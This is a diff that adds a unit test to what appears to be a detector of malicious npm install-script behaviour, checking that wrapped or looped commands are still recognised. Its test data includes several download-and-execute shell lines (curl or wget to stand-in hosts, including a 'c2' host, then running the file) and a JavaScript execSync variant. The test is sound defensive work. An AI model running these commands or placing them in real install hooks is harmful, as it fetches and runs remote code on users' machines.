@@ -678,6 +678,23 @@ class NpmGaps(unittest.TestCase):
         got = js_code("function f(u) { require('child_process').exec('curl ' + u + ' | sh'); }\nf('https://x.example.invalid/a');\n")
         self.assertIn(("download_exec", "import"), got)                # not plain computation: read as before
 
+    def test_run_target_after_wrappers_and_in_loops(self):
+        """`nohup bash -c 'while true; do python3 /tmp/x; done'` runs /tmp/x: wrappers and loop words are skipped."""
+        def facts(cmd):
+            ctx = behavior.Context()
+            ctx.shell(cmd, "install", "package.json#postinstall", 1)
+            return {f for f, *_ in ctx.facts}
+        for cmd in ("curl -o /tmp/ld.py -s https://x.example.invalid/p && nohup bash -c 'while true; do python3 /tmp/ld.py "
+                    "https://c2.example.invalid; sleep 2; done' > /dev/null 2>&1 &",
+                    "wget -q -O /tmp/a https://x.example.invalid/a; setsid timeout 30 nice -n 5 sh /tmp/a",
+                    "curl -s -o /tmp/b https://x.example.invalid/b; for i in 1 2 3; do env -i FOO=1 bash /tmp/b; done"):
+            self.assertIn("download_exec", facts(cmd), cmd)
+        for cmd in ("while true; do echo hi; sleep 1; done", "for f in *.js; do node $f; done", "nohup npm run build &"):
+            self.assertEqual(facts(cmd), set(), cmd)
+        got = js_code("const { execSync } = require('child_process');\nconst u = process.argv[2];\n"
+                      "execSync(`curl -o /tmp/ld.py -s ${u} && nohup bash -c 'while true; do python3 /tmp/ld.py; done' &`);\n")
+        self.assertIn(("download_exec", "import"), got)
+
 
 class JSNormal(unittest.TestCase):
     def test_sdk_sends_its_key_to_its_api(self):
